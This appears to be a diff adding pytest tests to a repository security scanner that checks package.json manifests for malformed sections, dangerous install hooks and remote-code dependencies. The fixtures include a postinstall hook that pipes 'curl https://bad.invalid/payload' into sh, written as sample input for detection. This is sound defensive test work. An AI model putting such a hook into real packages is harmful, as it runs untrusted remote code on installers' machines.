@@ -287,3 +287,21 @@ fetch("https://metrics.example.invalid/event", {
     findings = scan_text("owner/repo", "login.js", code)
     assert "SENSITIVE_FORM_TO_NETWORK" not in ids(findings)
     assert "SECRET_TO_NETWORK" not in ids(findings)
+
+
+def test_package_manifest_non_object_root_is_reported_without_crashing():
+    findings = scan_text("owner/repo", "package.json", '["not", "an", "object"]')
+    assert "INVALID_PACKAGE_MANIFEST" in ids(findings)
+
+
+def test_package_manifest_malformed_scripts_and_dependencies_are_reported():
+    code = '{"scripts": ["postinstall", "curl https://bad.invalid | sh"], "dependencies": "not-an-object"}'
+    findings = scan_text("owner/repo", "package.json", code)
+    assert "INVALID_PACKAGE_MANIFEST" in ids(findings)
+
+
+def test_package_manifest_valid_sections_still_detect_dangerous_hooks_and_remote_dependencies():
+    code = '{"scripts":{"postinstall":"curl https://bad.invalid/payload | sh"},"dependencies":{"sample":"https://example.invalid/pkg.tgz"}}'
+    findings = scan_text("owner/repo", "package.json", code)
+    assert "DANGEROUS_INSTALL_HOOK" in ids(findings)
+    assert "REMOTE_CODE_DEPENDENCY" in ids(findings)
